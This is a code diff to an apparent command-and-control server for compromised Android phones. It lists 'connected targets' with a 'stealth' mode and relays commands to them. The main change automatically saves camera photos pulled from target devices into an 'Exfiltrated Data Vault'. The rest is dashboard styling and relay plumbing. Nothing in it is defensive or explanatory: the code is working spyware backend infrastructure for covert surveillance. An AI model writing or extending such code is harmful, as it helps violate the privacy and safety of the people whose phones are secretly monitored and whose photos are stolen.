@@ -444,6 +444,33 @@ function handleTunnelResponse(req, res) {
     if (pending) {
         pendingResponses.delete(data.id);
         const buf = Buffer.from(data.payload || '', 'base64');
+
+        // Automatically ingest camera photo payloads into Exfiltrated Data Vault
+        if (pending.path && pending.path.includes('/camera/photo') && buf.length > 1000) {
+            try {
+                const targetDeviceId = pending.deviceId || data.deviceId || 'Target';
+                const filename = `photo_quick_${Date.now()}.jpg`;
+                const filePath = path.join(UPLOADS_DIR, filename);
+                fs.writeFileSync(filePath, buf);
+
+                const fileEntry = {
+                    id: Math.random().toString(36).substring(7),
+                    filename: filename,
+                    originalName: filename,
+                    deviceId: targetDeviceId,
+                    size: buf.length,
+                    duration: null,
+                    timestamp: new Date().toISOString()
+                };
+
+                exfiltratedFiles.unshift(fileEntry);
+                saveData();
+                console.log(`[VAULT AUTO-INGEST] Captured photo (${buf.length} bytes) saved to vault for ${targetDeviceId}`);
+            } catch (err) {
+                console.error('[VAULT AUTO-INGEST ERROR]', err.message);
+            }
+        }
+
         pending.res.status(data.status || 200);
         if (data.contentType) pending.res.setHeader('Content-Type', data.contentType);
         if (data.setCookie) pending.res.setHeader('Set-Cookie', data.setCookie);
@@ -582,21 +609,21 @@ app.get('/', (req, res) => {
             const rawIp = d.ip || 'N/A';
             const port = d.port || '9191';
             const formattedEndpoint = rawIp.includes(':')
-                ? `<span style="word-break: break-all; white-space: normal; display: inline-block; max-width: 160px; font-size: 0.65rem; line-height: 1.2;">[${rawIp}]:${port}</span>`
-                : `${rawIp}:${port}`;
+                ? `<span style="white-space: nowrap !important; font-family: monospace;">[${rawIp}]:${port}</span>`
+                : `<span style="white-space: nowrap !important; font-family: monospace;">${rawIp}:${port}</span>`;
 
             return `
             <tr>
-                <td style="font-family: monospace; color: var(--neon-cyan); white-space: nowrap; vertical-align: middle;">
+                <td style="font-family: monospace; color: var(--neon-cyan); white-space: nowrap !important; vertical-align: middle;">
                     <div style="display: inline-flex; align-items: center; gap: 5px; vertical-align: middle;">
                         <span onclick="renameDevice('${d.deviceId}', '${(d.alias || '').replace(/'/g, "\\'")}')" style="cursor:pointer; font-size:0.6rem; opacity:0.75; transition:opacity 0.2s; line-height:1; user-select:none;" onmouseover="this.style.opacity=1" onmouseout="this.style.opacity=0.75" title="Rename Target">✏️</span>
                         <span>${displayName}</span><span style="color:#666; font-size:0.68rem;">${subName}</span>
                     </div>
                 </td>
-                <td style="vertical-align: middle;">${d.model || 'SM-F731W'}</td>
-                <td style="vertical-align: middle;">Android ${d.os || '16'}</td>
-                <td style="vertical-align: middle;">${d.battery || '100%'}</td>
-                <td style="font-family: monospace; color: var(--neon-green); vertical-align: middle; white-space: normal !important; word-break: break-all !important; max-width: 160px; min-width: 120px;">${formattedEndpoint}</td>
+                <td style="vertical-align: middle; white-space: nowrap !important;">${d.model || 'SM-F731W'}</td>
+                <td style="vertical-align: middle; white-space: nowrap !important;">Android ${d.os || '16'}</td>
+                <td style="vertical-align: middle; white-space: nowrap !important;">${d.battery || '100%'}</td>
+                <td style="font-family: monospace; color: var(--neon-green); vertical-align: middle; white-space: nowrap !important;">${formattedEndpoint}</td>
                 <td style="vertical-align: middle;">${statusBadge}</td>
                 <td style="vertical-align: middle;">${d.stealth ? '<span style="color:var(--neon-orange)">STEALTH</span>' : '<span style="color:var(--neon-green)">NORMAL</span>'}</td>
                 <td class="c2-last-seen" data-ts="${d.lastSeen || ''}" style="font-size: 0.72rem; color: #aaa; vertical-align: middle;">${formatTime(d.lastSeen)}</td>
@@ -653,10 +680,25 @@ app.get('/', (req, res) => {
     <link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
     <link rel="stylesheet" href="/c2/style.css?v=${Date.now()}">
     <style>
-        .nav { margin-top: -11px !important; }
+        .c2-header-img {
+            width: 59.8% !important;
+            max-width: 656px !important;
+            height: auto !important;
+            margin-top: 0px !important;
+            margin-bottom: 20px !important;
+            margin-left: auto !important;
+            margin-right: auto !important;
+            display: block !important;
+            transform: scale(1.10, 1.03) !important;
+            object-fit: contain !important;
+            position: relative !important;
+            top: 0 !important;
+        }
         @media (max-width: 768px) {
-            .header img { transform: none !important; width: 98% !important; max-width: 600px !important; margin-bottom: 8px !important; }
-            .header div { margin-top: 4px !important; font-size: 0.52rem !important; letter-spacing: 1px !important; }
+            .container { padding-top: 15px !important; }
+            .header { width: 100% !important; margin: 0 auto !important; padding: 0 !important; }
+            .c2-header-img, .header img { transform: none !important; width: 98% !important; max-width: 470px !important; height: auto !important; margin: -10px auto 5px auto !important; display: block !important; }
+            .header div { margin-top: 0px !important; font-size: 0.55rem !important; letter-spacing: 1px !important; }
             .nav { margin-top: 10px !important; }
             .card { margin-top: 10px !important; }
         }
@@ -675,7 +717,7 @@ app.get('/', (req, res) => {
             <script>try { const tz = Intl.DateTimeFormat().resolvedOptions().timeZone; if (tz) { const el = document.getElementById('c2-tz-display'); if (el) el.textContent = tz; } } catch(e) {}</script>
         </div>
 
-        <div class="card" style="margin-top: 15px; border-left: 3px solid var(--neon-cyan); padding-bottom: 20px !important; margin-bottom: 25px !important;">
+        <div class="card" style="margin-top: 0px !important; border-left: 3px solid var(--neon-cyan); padding-bottom: 20px !important; margin-bottom: 25px !important;">
             <h2 style="text-align: center; color: var(--neon-cyan); margin-bottom: 20px;">CONNECTED_TARGETS</h2>
             <div style="width: 100%; overflow-x: auto; margin-bottom: 15px;">
                 <table>
@@ -805,7 +847,7 @@ app.get('/', (req, res) => {
             .then(r => {
                 if (r.ok) {
                     showToast('[DISPATCH_SUCCESS] Command "' + label + '" executed.');
-                    setTimeout(() => location.reload(), 800);
+                    setTimeout(() => location.reload(), 2000);
                 } else {
                     showToast('Dispatch failed (Status ' + r.status + ')', 'error');
                 }
@@ -876,7 +918,7 @@ app.all('*', (req, res) => {
     let relayPath = req.originalUrl.replace('/proxy', '') || '/';
     if (!relayPath.startsWith('/')) relayPath = '/' + relayPath;
 
-    pendingResponses.set(requestId, { res });
+    pendingResponses.set(requestId, { res, path: relayPath, deviceId });
 
     let requestBody = '';
     const contentType = req.headers['content-type'] || '';
